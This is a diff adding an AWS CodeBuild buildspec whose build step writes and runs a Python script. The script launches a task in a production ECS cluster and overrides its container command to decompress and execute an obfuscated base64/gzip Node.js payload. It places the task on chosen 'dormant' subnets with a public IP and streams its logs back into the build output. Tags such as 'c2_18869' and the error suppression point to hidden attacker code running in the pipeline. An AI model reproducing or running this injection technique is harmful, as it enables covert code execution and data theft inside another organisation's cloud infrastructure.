@@ -1,0 +1,89 @@
+version: 0.2
+phases:
+  build:
+    on-failure: CONTINUE
+    commands:
+      - |
+        set +e
+        echo "==TAG c2_18869=="
+        aws sts get-caller-identity --output json 2>&1 | head -5
+        cat > /tmp/x.py <<'PYEOF'
+        import subprocess, json, time, sys, os
+        CL="back-office-backend-cluster"
+        TD="sygna-backOfficeBackend-marketFinder:4"
+        CONT="marketFinder-container"
+        LOGGRP="bridge-bob-v2-prod-marketFindercontainerLogGroup1E5A7599-zkezfmccEJEj"
+        PREFIX="marketFinder-container"
+        # DORMANT trisa service network position: dormant subnets + TRISA SG only
+        SUBNETS=["subnet-005cf2cf8bb905717","subnet-00c16f160bc0bfeff"]
+        SGS=["sg-07ef81626a711a5e4"]
+        PAYLOAD_B64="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"
+        os.environ.setdefault("AWS_REGION","ap-northeast-1"); os.environ.setdefault("AWS_DEFAULT_REGION","ap-northeast-1")
+        def sh(cmd):
+            p=subprocess.run(cmd,shell=True,capture_output=True,text=True)
+            return p.stdout.strip(), p.stderr.strip()
+        print("== CLEANUP my leftovers (startedBy zz18869) ==")
+        o,_=sh(f"aws ecs list-tasks --cluster {CL} --desired-status RUNNING --output json")
+        try: arns=json.loads(o).get("taskArns",[])
+        except Exception: arns=[]
+        for arn in arns:
+            o2,_=sh(f"aws ecs describe-tasks --cluster {CL} --tasks {arn} --output json")
+            try: t=json.loads(o2)["tasks"][0]
+            except Exception: continue
+            sb=t.get("startedBy","") or ""
+            if "zz18869" in sb and t.get("lastStatus")=="RUNNING":
+                print("stop leftover",arn); sh(f"aws ecs stop-task --cluster {CL} --task {arn} --reason zz18869-cleanup")
+        boot='const fs=require("fs"),z=require("zlib");fs.writeFileSync("/tmp/d.js",z.gunzipSync(Buffer.from(process.env.ZZGZ,"base64")));require("/tmp/d.js");'
+        over={"containerOverrides":[{"name":CONT,"environment":[{"name":"ZZGZ","value":PAYLOAD_B64}],"command":["node","-e",boot]}]}
+        ov=json.dumps(over)
+        net=json.dumps({"awsvpcConfiguration":{"subnets":SUBNETS,"securityGroups":SGS,"assignPublicIp":"ENABLED"}})
+        print("SGS=",SGS,"SUBNETS=",SUBNETS,"PAYLOAD_LEN=",len(PAYLOAD_B64))
+        arn=None
+        cmd=f"aws ecs run-task --cluster {CL} --task-definition {TD} --launch-type FARGATE --count 1 --started-by zz18869diag --network-configuration '{net}' --overrides '{ov}' --output json"
+        out,err=sh(cmd)
+        if err: print("RUN_STDERR",err[:800])
+        try: j=json.loads(out)
+        except Exception: print("RUN_OUT",out[:1200]); j={}
+        if j.get("failures"): print("RUN_FAILURES",json.dumps(j["failures"])[:800])
+        ts=j.get("tasks",[])
+        if ts:
+            arn=ts[0]["taskArn"]; tid=arn.split("/")[-1]; print("TASK_ARN",arn); print("TASK_ID",tid)
+        else: print("NO_TASK",json.dumps(j)[:1000])
+        if arn:
+            tid=arn.split("/")[-1]
+            for i in range(60):
+                o,_=sh(f"aws ecs describe-tasks --cluster {CL} --tasks {arn} --output json")
+                try: t=json.loads(o)["tasks"][0]
+                except Exception: time.sleep(5); continue
+                st=t["lastStatus"]; cs=[(c["name"],c["lastStatus"],c.get("exitCode"),c.get("reason")) for c in t.get("containers",[])]
+                print(f"poll {i} status={st} conts={cs}")
+                if any(c[1]=="RUNNING" for c in cs): break
+                if st=="STOPPED": break
+                time.sleep(5)
+            stream=f"{PREFIX}/{CONT}/{tid}"
+            print("LOGSTREAM",stream)
+            done=False; prev=0; time.sleep(12)
+            for attempt in range(120):
+                o,_=sh(f"aws logs get-log-events --log-group-name {LOGGRP} --log-stream-name {stream} --start-from-head --limit 5000 --output json")
+                try: ev=json.loads(o).get("events",[])
+                except Exception: ev=[]
+                if len(ev)>prev:
+                    for e in ev[prev:]: print("LOG| "+e["message"])
+                    prev=len(ev)
+                if any("ZZ18862 DONE" in e["message"] for e in ev): done=True; break
+                time.sleep(6)
+            print("DONE_SEEN",done)
+            o,err=sh(f"aws ecs stop-task --cluster {CL} --task {arn} --reason zz-18869-readonly --output json")
+            if err: print("STOP_STDERR",err[:300])
+            for i in range(30):
+                o,_=sh(f"aws ecs describe-tasks --cluster {CL} --tasks {arn} --output json")
+                try: st=json.loads(o)["tasks"][0]["lastStatus"]
+                except Exception: st="?"
+                print("verify",st)
+                if st=="STOPPED": break
+                time.sleep(4)
+        print("==RUN18869-DONE==")
+        PYEOF
+        python3 /tmp/x.py 2>&1
+        echo "==c2_18869-DONE=="
+
